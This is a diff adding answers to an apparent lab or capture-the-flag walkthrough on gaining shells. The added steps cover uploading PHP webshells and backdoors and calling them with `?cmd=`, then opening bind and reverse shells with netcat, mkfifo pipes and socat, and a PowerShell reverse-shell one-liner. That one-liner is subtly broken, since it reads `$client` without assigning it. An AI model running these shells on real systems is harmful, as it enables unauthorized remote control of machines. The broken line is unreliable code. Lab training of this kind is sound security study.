@@ -75,24 +75,38 @@
 
 # Practice and Examples
 ## Try uploading a webshell to the Linux box, then use the command: nc <LOCAL-IP> <PORT> -e /bin/bash to send a reverse shell back to a waiting listener on your own machine.
+Search for a backdoor to upload to the website such as [this one](https://gist.github.com/sente/4dbb2b7bdda2647ba80b). Once uploaded you can access the backdoor by going to `IP/uploads/filename.php`. Append `?cmd=command` to pass a command to the backdoor. Start a listener on your device by using `nc -lnvp PORT` and pass the command `nc DEVICE-IP PORT -e /bin/bash` and you should get a shell on your device.
+
 **No answer needed**
 
 ## Navigate to /usr/share/webshells/php/php-reverse-shell.php in Kali and change the IP and port to match your tun0 IP with a custom port. Set up a netcat listener, then upload and activate the shell.
+Follow the instructions of the task. Upload the shell on the linux-machine and submit the upload. After the shell is submitted start a listener on your device using `nc -lnvp PORT` and start the shell by clicking on the link given by the machine after submitting the shell. By clicking the link you should get the desired shell.
+
 **No answer needed**
 
 ## Log into the Linux machine over SSH using the credentials in task 14. Use the techniques in Task 8 to experiment with bind and reverse netcat shells.
+Connect to the ssh-port by using `ssh shell@IP` and the given password. Once logged in you can establish a bind shell using `nc -lnvp PORT -e /bin/bash` or `mkfifo /tmp/f; nc -lvnp PORT < /tmp/f | /bin/sh >/tmp/f 2>&1; rm /tmp/f` and connecting to the shell by using `nc IP PORT`. To establish a reverse shell use `nc -lnvp PORT` on your device and `nc IP PORT -e /bin/bash` or `mkfifo /tmp/f; nc IP PORT < /tmp/f | /bin/sh >/tmp/f 2>&1; rm /tmp/f` on the linux-machine. 
+
 **No answer needed**
 
 ## Practice reverse and bind shells using Socat on the Linux machine. Try both the normal and special techniques.
+While the ssh-connection is established you can use `sudo socat tcp-l:PORT EXEC:"/bin/bash"` to establish a bind shell on the linux machine. To connect to the shell use `socat tcp:IP:PORT -`. To establish a reverse shell use `sudo socat tcp:IP:PORT EXEC:"/bin/bash"` on the linux-machine and `socat tcp-l:PORT -` on your local machine.
+For the special bind shell use `socat tcp-l:PORT EXEC:"bash -li",pty,stderr,sigint,setsid,sane
+` on the linux-machine and `socat tcp:IP:PORT -` on your local device. For the reverse shell you have to use `sudo socat tcp:IP:PORT EXEC:"bash -li",pty,stderr,sigint,setsid,sane` on the linux machine and `socat tcp-l:PORT -`on your own device.
+
 **No answer needed**
 
 ## Look through [Payloads all the Things](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md) and try some of the other reverse shell techniques. Try to analyse them and see why they work.
+
 **No answer needed**
 
 ## Switch to the Windows VM. Try uploading and activating the php-reverse-shell. Does this work?
+Enter the IP and upload the reverse-shell we used previously in this task. Submit the shell and start a listener on your device using `nc -lnvp PORT`. Click on the link provided after the submission and you will see that there is an attempt to establish a shell. The shell does not work however.
 **No answer needed**
 
 ## Upload a webshell on the Windows target and try to obtain a reverse shell using Powershell.
+If you are using Kali you can use the php-backdoor located at "/usr/share/webshells/php/simple-backdoor.php". After uploading this webshell you can pass commands to the shell by appending "?cmd=command" to the link provided by the windows-machine after the submission of the shell. By starting a listener using `nc -lnvp PORT` and passing the command `powershell -NoP -NonI -W Hidden -Exec Bypass -Command New-Object System.Net.Sockets.TCPClient("IP",PORT);$s=$client.GetStream();[byte[]]$b=0..65535|%{0};while(($i = $s.Read($b, 0, $b.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($b,0, $i);$sb = (iex $data 2>&1 | Out-String );$sb2=$sb+"PS "+(pwd).Path+"> ";$sbt = ([text.encoding]::ASCII).GetBytes($sb2);$s.Write($sbt,0,$sbt.Length);$s.Flush()};$client.Close()` to the shell you can establish a reverse shell.
+
 **No answer needed**
 
 ## The webserver is running with SYSTEM privileges. Create a new user and add it to the "administrators" group, then login over RDP or WinRM.
